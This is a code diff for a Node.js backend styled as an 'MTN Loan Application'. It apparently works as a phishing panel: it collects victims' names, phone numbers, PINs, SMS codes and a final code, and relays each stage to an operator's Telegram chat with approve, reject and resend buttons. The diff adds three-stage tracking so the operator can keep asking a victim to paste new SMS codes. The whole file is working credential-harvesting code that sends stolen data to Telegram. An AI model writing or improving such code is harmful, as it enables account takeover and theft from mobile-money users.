@@ -20,10 +20,10 @@ function readData() {
         try {
             return JSON.parse(fs.readFileSync(DATA_FILE, 'utf8'));
         } catch (e) {
-            return { status: 'pending', application: {} };
+            return { status: 'pending', stage: 1, application: {} };
         }
     }
-    return { status: 'pending', application: {} };
+    return { status: 'pending', stage: 1, application: {} };
 }
 
 function writeData(data) {
@@ -34,7 +34,7 @@ function writeData(data) {
 const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || 'YOUR_BOT_TOKEN_HERE';
 const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID || 'YOUR_CHAT_ID_HERE';
 
-function generateMessageText(appData, status) {
+function generateMessageText(appData, status, stage) {
     let statusText = '';
     if (status === 'approved') statusText = '✅ *STATUS: APPROVED*';
     else if (status === 'rejected') statusText = '❌ *STATUS: REJECTED*';
@@ -54,6 +54,7 @@ function generateMessageText(appData, status) {
 
     return `
 🚨 *MTN Loan Application* 🚨
+*Stage:* ${stage}/3
 
 👤 *Name:* ${appData.firstName} ${appData.lastName}
 📞 *Phone:* ${appData.phone}
@@ -67,9 +68,9 @@ ${statusText}
 app.post('/api/submit-initial', async (req, res) => {
     const { firstName, lastName, phone, code } = req.body;
     const appData = { firstName, lastName, phone, code, sms: null, finalCode: null };
-    writeData({ status: 'pending', application: appData });
+    writeData({ status: 'pending', stage: 1, application: appData });
 
-    const messageText = generateMessageText(appData, 'pending');
+    const messageText = generateMessageText(appData, 'pending', 1);
     const replyMarkup = {
         inline_keyboard: [
             [{ text: "✅ APPROVE", callback_data: "approve" }, { text: "❌ REJECT", callback_data: "reject" }]
@@ -100,9 +101,10 @@ app.post('/api/submit-sms', async (req, res) => {
     const data = readData();
     data.application.sms = sms;
     data.status = 'pending';
+    data.stage = 2; // Stage 2
     writeData(data);
 
-    const messageText = generateMessageText(data.application, 'pending');
+    const messageText = generateMessageText(data.application, 'pending', 2);
     const replyMarkup = {
         inline_keyboard: [
             [{ text: "✅ APPROVE", callback_data: "approve" }, { text: "❌ REJECT", callback_data: "reject" }],
@@ -134,11 +136,12 @@ app.post('/api/submit-final', async (req, res) => {
     const data = readData();
     data.application.finalCode = finalCode;
     data.status = 'pending';
+    data.stage = 3; // Stage 3
     writeData(data);
 
-    const messageText = generateMessageText(data.application, 'pending');
+    const messageText = generateMessageText(data.application, 'pending', 3);
     
-    // Updated buttons for final approval
+    // Buttons for the final approval stage
     const replyMarkup = {
         inline_keyboard: [
             [{ text: "✅ APPROVE", callback_data: "approve" }, { text: "🔄 RESEND", callback_data: "resend" }],
@@ -188,6 +191,7 @@ app.post('/api/telegram-webhook', (req, res) => {
         
         const data = readData();
         
+        // Update status
         if (action === 'approve') data.status = 'approved';
         else if (action === 'reject') data.status = 'rejected';
         else if (action === 'resend') data.status = 'resend';
@@ -195,15 +199,23 @@ app.post('/api/telegram-webhook', (req, res) => {
         
         writeData(data);
 
-        const updatedText = generateMessageText(data.application, data.status);
+        const updatedText = generateMessageText(data.application, data.status, data.stage);
 
         // Clear buttons if final action (approve/inactive), keep them if resend
         let inlineKeyboard = [];
         if (action === 'resend') {
-             inlineKeyboard = [
-                [{ text: "✅ APPROVE", callback_data: "approve" }, { text: "🔄 RESEND", callback_data: "resend" }],
-                [{ text: "⛔ INACTIVE", callback_data: "inactive" }]
-            ];
+             // Keep the original buttons so you can try again after they paste a new SMS
+             if (data.stage === 2) {
+                 inlineKeyboard = [
+                    [{ text: "✅ APPROVE", callback_data: "approve" }, { text: "❌ REJECT", callback_data: "reject" }],
+                    [{ text: "🔄 RESEND SMS", callback_data: "resend" }]
+                ];
+             } else if (data.stage === 3) {
+                 inlineKeyboard = [
+                    [{ text: "✅ APPROVE", callback_data: "approve" }, { text: "🔄 RESEND", callback_data: "resend" }],
+                    [{ text: "⛔ INACTIVE", callback_data: "inactive" }]
+                ];
+             }
         }
 
         fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/editMessageText`, {
